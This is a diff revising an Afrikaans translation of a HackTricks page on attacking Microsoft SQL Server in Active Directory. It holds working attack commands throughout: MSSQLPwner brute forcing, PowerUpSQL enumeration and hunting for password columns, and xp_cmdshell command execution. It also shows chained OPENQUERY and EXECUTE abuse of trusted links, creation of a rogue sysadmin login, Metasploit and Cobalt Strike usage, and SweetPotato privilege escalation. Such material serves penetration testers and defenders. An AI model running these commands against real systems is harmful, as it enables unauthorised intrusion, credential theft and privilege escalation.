@@ -1,15 +1,16 @@
-# MSSQL AD Abuse
+# <span class="translation-source-anchor" id="mssql-ad-abuse"></span>MSSQL AD-misbruik
 
 {{#include ../../banners/hacktricks-training.md}}
 
 
-## **MSSQL Enumerasie / Discovery**
+## <span class="translation-source-anchor" id="mssql-enumeration--discovery"></span>**MSSQL-enumerasie / ontdekking**
 
 ### Python
 
-Die [MSSQLPwner](https://github.com/ScorpionesLabs/MSSqlPwner)-tool is gebaseer op Impacket. Dit ondersteun authentication met Kerberos-tickets en attacks deur linked-server-kettings.<sup>[[1]](#references)</sup>
+Die [MSSQLPwner](https://github.com/ScorpionesLabs/MSSqlPwner)-nutsding is op Impacket gebaseer. Dit ondersteun verifikasie met Kerberos-kaartjies en aanvalle deur gekoppelde bedienerkettings.<sup>[[1]](#references)</sup>
 
 <figure><img src="https://raw.githubusercontent.com/ScorpionesLabs/MSSqlPwner/main/assets/interractive.png"></figure>
+  
 ```shell
 # Interactive mode
 mssqlpwner corp.com/user:lab@192.168.1.65 -windows-auth interactive
@@ -79,7 +80,9 @@ mssqlpwner hosts.txt brute -ul users.txt -pl passwords.txt
 mssqlpwner hosts.txt brute -ul users.txt -hl hashes.txt
 
 ```
-### Enumerering vanaf die netwerk sonder domeinsessie
+
+### <span class="translation-source-anchor" id="enumerating-from-the-network-without-domain-session"></span>Enumerasie vanaf die netwerk sonder ’n domeinsessie
+
 ```
 
 # Interactive mode
@@ -87,14 +90,18 @@ mssqlpwner hosts.txt brute -ul users.txt -hl hashes.txt
 mssqlpwner corp.com/user:lab@192.168.1.65 -windows-auth interactive
 
 ```
+
 ---
 ### PowerShell
 
 Die PowerShell-module [PowerUpSQL](https://github.com/NetSPI/PowerUpSQL) bied funksies vir ontdekking, ouditering en uitbuiting in SQL Server-omgewings.<sup>[[2]](#references)</sup>
+
 ```bash
 Import-Module .\PowerupSQL.psd1
 ```
-### Enumerasie vanaf die netwerk sonder 'n domeinsessie
+
+### <span class="translation-source-anchor" id="enumerating-from-the-network-without-domain-session-1"></span>Enumerasie vanaf die netwerk sonder ’n domeinsessie
+
 ```bash
 # Get local MSSQL instance (if any)
 Get-SQLInstanceLocal
@@ -108,7 +115,9 @@ Get-Content c:\temp\computers.txt | Get-SQLInstanceScanUDP –Verbose –Threads
 #The discovered MSSQL servers must be on the file: C:\temp\instances.txt
 Get-SQLInstanceFile -FilePath C:\temp\instances.txt | Get-SQLConnectionTest -Verbose -Username test -Password test
 ```
-### Enumerasie vanuit die domein
+
+### <span class="translation-source-anchor" id="enumerating-from-inside-the-domain"></span>Enumerasie van binne die domein
+
 ```bash
 # Get local MSSQL instance (if any)
 Get-SQLInstanceLocal
@@ -122,7 +131,7 @@ Get-SQLInstanceDomain | Get-SQLServerinfo -Verbose
 Invoke-SQLAuditWeakLoginPw
 
 # Search SPNs of common software and try the default creds
-Get-SQLServerDefaultLoginPw
+Get-SQLServerDefaultLoginPw 
 
 #Test connections with each one
 Get-SQLInstanceDomain | Get-SQLConnectionTestThreaded -verbose
@@ -133,9 +142,11 @@ Get-SQLInstanceDomain | Get-SQLServerInfo -Verbose
 # Get DBs, test connections and get info in one line
 Get-SQLInstanceDomain | Get-SQLConnectionTest | ? { $_.Status -eq "Accessible" } | Get-SQLServerInfo
 ```
-## Basiese MSSQL-misbruik
 
-### Toegang tot DB
+## <span class="translation-source-anchor" id="mssql-basic-abuse"></span>Basiese MSSQL-misbruik
+
+### <span class="translation-source-anchor" id="access-db"></span>Toegangsdatabasis
+
 ```bash
 # List databases
 Get-SQLInstanceDomain | Get-SQLDatabase
@@ -159,29 +170,33 @@ Invoke-SQLDumpInfo -Verbose -Instance "dcorp-mssql"
 ## This won't use trusted SQL links
 Get-SQLInstanceDomain | Get-SQLConnectionTest | ? { $_.Status -eq "Accessible" } | Get-SQLColumnSampleDataThreaded -Keywords "password" -SampleSize 5 | select instance, database, column, sample | ft -autosize
 ```
+
 ### MSSQL RCE
 
-Dit kan ook moontlik wees om **opdragte uit te voer** op die MSSQL-host deur `xp_cmdshell`.<sup>[[5]](#references)</sup>
+Dit kan ook moontlik wees om **opdragte uit te voer** op die MSSQL-gasheer deur middel van `xp_cmdshell`.<sup>[[5]](#references)</sup>
+
 ```bash
 Invoke-SQLOSCmd -Instance "srv.sub.domain.local,1433" -Command "whoami" -RawResults
 # Invoke-SQLOSCmd automatically checks if xp_cmdshell is enable and enables it if necessary
 ```
-Gaan die bladsy na waarna in die **volgende afdeling verwys word om dit handmatig te doen.**
 
-### MSSQL Basic Hacking Tricks
+Kyk op die bladsy waarna in die **volgende afdeling verwys word om dit handmatig te doen.**
+
+### <span class="translation-source-anchor" id="mssql-basic-hacking-tricks"></span>Basiese MSSQL-inbraaktruuks
 
 
 {{#ref}}
 ../../network-services-pentesting/pentesting-mssql-microsoft-sql-server/
 {{#endref}}
 
-## MSSQL Trusted Links
+## <span class="translation-source-anchor" id="mssql-trusted-links"></span>MSSQL-vertroude skakels
 
-As een MSSQL-instansie ’n ander een vertrou deur middel van ’n linked-server-konfigurasie, kan ’n gebruiker met voldoende toestemmings **daardie trust relationship gebruik om queries op die ander instansie uit te voer**. Hierdie skakels kan geketting word, wat moontlik ’n verkeerd gekonfigureerde server kan bereik waarop die gebruiker commands kan uitvoer.<sup>[[3]](#references)</sup>
+As een MSSQL-instansie ’n ander een vertrou deur ’n gekoppelde bediener-konfigurasie, kan ’n gebruiker met voldoende toestemmings **daardie vertrouensverhouding gebruik om navrae op die ander instansie uit te voer**. Hierdie skakels kan geketting word, wat moontlik toegang bied tot ’n verkeerd opgestelde bediener waarop die gebruiker opdragte kan uitvoer.<sup>[[3]](#references)</sup>
 
-**Die skakels tussen databasisse werk selfs oor forest trusts heen.**
+**Die skakels tussen databasisse werk selfs oor woudtrustverhoudings heen.**
 
-### Powershell Misbruik
+### <span class="translation-source-anchor" id="powershell-abuse"></span>PowerShell-misbruik
+
 ```bash
 #Look for MSSQL links from an accessible instance
 Get-SQLServerLink -Instance dcorp-mssql -Verbose #Check for DatabaseLinkId > 0
@@ -213,51 +228,61 @@ Get-SQLQuery -Instance "sql.domain.io,1433" -Query 'EXEC(''sp_configure ''''xp_c
 ## If you see the results of @@selectname, it worked
 Get-SQLQuery -Instance "sql.rto.local,1433" -Query 'SELECT * FROM OPENQUERY("sql.rto.external", ''select @@servername; exec xp_cmdshell ''''powershell whoami'''''');'
 ```
-Nog ’n tool wat gebruik kan word, is [**SharpSQLPwn**](https://github.com/lefayjey/SharpSQLPwn):<sup>[[6]](#references)</sup>
+
+Nog ’n nutsding wat gebruik kan word, is [**SharpSQLPwn**](https://github.com/lefayjey/SharpSQLPwn):<sup>[[6]](#references)</sup>
+
 ```bash
 SharpSQLPwn.exe /modules:LIC /linkedsql:<fqdn of SQL to exeecute cmd in> /cmd:whoami /impuser:sa
 # Cobalt Strike
 inject-assembly 4704 ../SharpCollection/SharpSQLPwn.exe /modules:LIC /linkedsql:<fqdn of SQL to exeecute cmd in> /cmd:whoami /impuser:sa
 ```
+
 ### Metasploit
 
-Jy kan maklik met Metasploit vir vertroude skakels kyk.
+Jy kan maklik met Metasploit vir vertroude skakels nagaan.
+
 ```bash
 #Set username, password, windows auth (if using AD), IP...
 msf> use exploit/windows/mssql/mssql_linkcrawler
 [msf> set DEPLOY true] #Set DEPLOY to true if you want to abuse the privileges to obtain a meterpreter session
 ```
-Metasploit probeer slegs die `OPENQUERY()`-funksie te abuse. As command execution deur `OPENQUERY()` misluk, probeer die `EXECUTE`-metode **manueel**, soos hieronder beskryf.<sup>[[4]](#references)</sup>
 
-### Handleiding - Openquery()
+Metasploit probeer slegs die `OPENQUERY()`-funksie misbruik. As die uitvoering van opdragte deur middel van `OPENQUERY()` misluk, probeer die `EXECUTE`-metode **handmatig**, soos hieronder beskryf.<sup>[[4]](#references)</sup>
 
-Vanaf **Linux** kan jy 'n MSSQL console shell met **sqsh** en **mssqlclient.py.** verkry.
+### <span class="translation-source-anchor" id="manual---openquery"></span>Handleiding - Openquery()
 
-Vanaf **Windows** kan jy ook die skakels vind en commands manueel uitvoer deur 'n **MSSQL client soos** [**HeidiSQL**](https://www.heidisql.com) te gebruik.<sup>[[7]](#references)</sup>
+Van **Linux** af kan jy ’n MSSQL-konsole-dop verkry met **sqsh** en **mssqlclient.py.**
 
-_Login met Windows authentication:_
+Vanaf **Windows** kan jy ook die skakels vind en opdragte met die hand uitvoer deur ’n **MSSQL-kliënt soos** [**HeidiSQL**](https://www.heidisql.com) te gebruik.<sup>[[7]](#references)</sup>
 
-![Metasploit - Handleiding - Openquery(): Login met Windows authentication](<../../images/image (808).png>)
+_Meld aan met Windows-verifikasie:_
 
-#### Vind betroubare skakels
+![Metasploit - Handleiding - Openquery(): Meld aan met Windows-verifikasie](<../../images/image (808).png>)
+
+#### <span class="translation-source-anchor" id="find-trustable-links"></span>Vind vertroude skakels
+
 ```sql
 select * from master..sysservers;
 EXEC sp_linkedservers;
 ```
-![Manual - Openquery() - Vind betroubare skakels: EXEC sp linkedservers;](<../../images/image (716).png>)
 
-#### Voer navrae in betroubare skakel uit
+![Handleiding - Openquery() - Vind vertroude skakels: EXEC sp linkedservers;](<../../images/image (716).png>)
 
-Voer navrae deur die skakel uit (voorbeeld: vind meer skakels in die nuwe toeganklike instansie):
+#### <span class="translation-source-anchor" id="execute-queries-in-trustable-link"></span>Voer navrae in ’n vertroude skakel uit
+
+Voer navrae deur die skakel uit (voorbeeld: vind meer skakels in die nuut toeganklike instansie):
+
 ```sql
 select * from openquery("dcorp-sql1", 'select * from master..sysservers')
 ```
+
 > [!WARNING]
-> Kontroleer waar dubbele en enkele aanhalingstekens gebruik word; dit is belangrik om hulle op daardie manier te gebruik.
+> Let op waar dubbele en enkele aanhalingstekens gebruik word; dit is belangrik om hulle so te gebruik.
 
-![Vind betroubare skakels - Voer navrae in betroubare skakel uit: Kontroleer waar dubbele en enkele aanhalingstekens gebruik word; dit is belangrik om hulle op daardie manier te gebruik](<../../images/image (643).png>)
+![Vind vertroude skakels - Voer navrae in ’n vertroude skakel uit: Let op waar dubbele en enkele aanhalingstekens gebruik word; dit is belangrik om hulle so te gebruik](<../../images/image (643).png>)
 
-Jy kan voortgaan om hierdie kettings van betroubare skakels handmatig te deurkruis.
+Jy kan hierdie kettings van vertroude skakels verder met die hand deurkruis.
+
 ```sql
 # First level RCE
 SELECT * FROM OPENQUERY("<computer>", 'select @@servername; exec xp_cmdshell ''powershell -w hidden -enc blah''')
@@ -265,28 +290,31 @@ SELECT * FROM OPENQUERY("<computer>", 'select @@servername; exec xp_cmdshell ''p
 # Second level RCE
 SELECT * FROM OPENQUERY("<computer1>", 'select * from openquery("<computer2>", ''select @@servername; exec xp_cmdshell ''''powershell -enc blah'''''')')
 ```
-Indien jy nie handelinge soos `exec xp_cmdshell` deur `OPENQUERY()` kan uitvoer nie, probeer die `EXECUTE`-metode.
 
-### Handleiding - EXECUTE
+As jy nie aksies soos `exec xp_cmdshell` deur `OPENQUERY()` kan uitvoer nie, probeer die `EXECUTE`-metode.
 
-Jy kan ook vertroude skakels met `EXECUTE` misbruik:
+### <span class="translation-source-anchor" id="manual---execute"></span>Handleiding - EXECUTE
+
+Jy kan vertroude skakels ook met `EXECUTE` misbruik:
+
 ```bash
 #Create user and give admin privileges
 EXECUTE('EXECUTE(''CREATE LOGIN hacker WITH PASSWORD = ''''P@ssword123.'''' '') AT "DOMINIO\SERVER1"') AT "DOMINIO\SERVER2"
 EXECUTE('EXECUTE(''sp_addsrvrolemember ''''hacker'''' , ''''sysadmin'''' '') AT "DOMINIO\SERVER1"') AT "DOMINIO\SERVER2"
 ```
-## Plaaslike Privilege Escalation
 
-Die **MSSQL service account** het dikwels die **`SeImpersonatePrivilege`**-gebruikersreg, wat die account toelaat om ’n kliënt ná authentication te impersonate.
+## <span class="translation-source-anchor" id="local-privilege-escalation"></span>Plaaslike voorregte-eskalasie
 
-’n Strategie waarmee baie outeurs vorendag gekom het, is om ’n SYSTEM-diens te dwing om by ’n rogue- of man-in-the-middle-diens wat die attacker skep, te authenticate. Hierdie rogue-diens kan dan die SYSTEM-diens impersonate terwyl dit probeer authenticate.
+Die **MSSQL-diensrekening** het dikwels die gebruikersreg **`SeImpersonatePrivilege`** , wat die rekening toelaat om ná verifikasie ’n kliënt na te boots.
 
-[SweetPotato](https://github.com/CCob/SweetPotato) versamel verskeie van hierdie tegnieke en kan deur Beacon se `execute-assembly`-command uitgevoer word.<sup>[[8]](#references)</sup>
+’n Strategie waarmee baie outeurs vorendag gekom het, is om ’n SYSTEM-diens te dwing om te verifieer by ’n skelm diens of ’n tussenpersoondiens wat deur die aanvaller geskep is. Hierdie skelm diens kan dan die SYSTEM-diens naboots terwyl dit probeer verifieer.
+
+[SweetPotato](https://github.com/CCob/SweetPotato) versamel verskeie van hierdie tegnieke en kan deur Beacon se `execute-assembly`-opdrag uitgevoer word.<sup>[[8]](#references)</sup>
 
 
 
-### SCCM Management Point NTLM Relay (OSD Secret Extraction)
-Kyk hoe die verstek SQL-rolle van SCCM **Management Points** misbruik kan word om Network Access Account- en Task-Sequence-secrets direk uit die site-database te dump:
+### <span class="translation-source-anchor" id="sccm-management-point-ntlm-relay-osd-secret-extraction"></span>SCCM-bestuurspunt-NTLM-aflos (onttrekking van OSD-geheime)
+Kyk hoe SCCM se verstek-SQL-rolle vir **bestuurspunte** misbruik kan word om Netwerktoegangrekening- en Taakvolgorde-geheime direk uit die werfdatabasis te stort:
 
 {{#ref}}
 sccm-management-point-relay-sql-policy-secrets.md
@@ -296,9 +324,9 @@ sccm-management-point-relay-sql-policy-secrets.md
 
 - [1] [ScorpionesLabs – MSSqlPwner](https://github.com/ScorpionesLabs/MSSqlPwner)
 - [2] [NetSPI – PowerUpSQL](https://github.com/NetSPI/PowerUpSQL)
-- [3] [Microsoft Learn – Gekoppelde servers (Database Engine)](https://learn.microsoft.com/en-us/sql/relational-databases/linked-servers/linked-servers-database-engine?view=sql-server-ver17)
-- [4] [Microsoft Learn – OPENQUERY](https://learn.microsoft.com/en-us/sql/t-sql/functions/openquery-transact-sql?view=sql-server-ver17)
-- [5] [Microsoft Learn – xp_cmdshell-bedienerkonfigurasie-opsie](https://learn.microsoft.com/en-us/sql/database-engine/configure-windows/xp-cmdshell-server-configuration-option?view=sql-server-ver17)
+- [3] [Microsoft Learn – Gekoppelde bedieners (Databasisenjin)](https://learn.microsoft.com/en-us/sql/relational-databases/linked-servers/linked-servers-database-engine?view=sql-server-ver17)
+- [4] [Microsoft Leer – OPENQUERY](https://learn.microsoft.com/en-us/sql/t-sql/functions/openquery-transact-sql?view=sql-server-ver17)
+- [5] [Microsoft Learn – xp_cmdshell-bedieneropstellingsopsie](https://learn.microsoft.com/en-us/sql/database-engine/configure-windows/xp-cmdshell-server-configuration-option?view=sql-server-ver17)
 - [6] [lefayjey – SharpSQLPwn](https://github.com/lefayjey/SharpSQLPwn)
 - [7] [HeidiSQL](https://www.heidisql.com)
 - [8] [CCob – SweetPotato](https://github.com/CCob/SweetPotato)
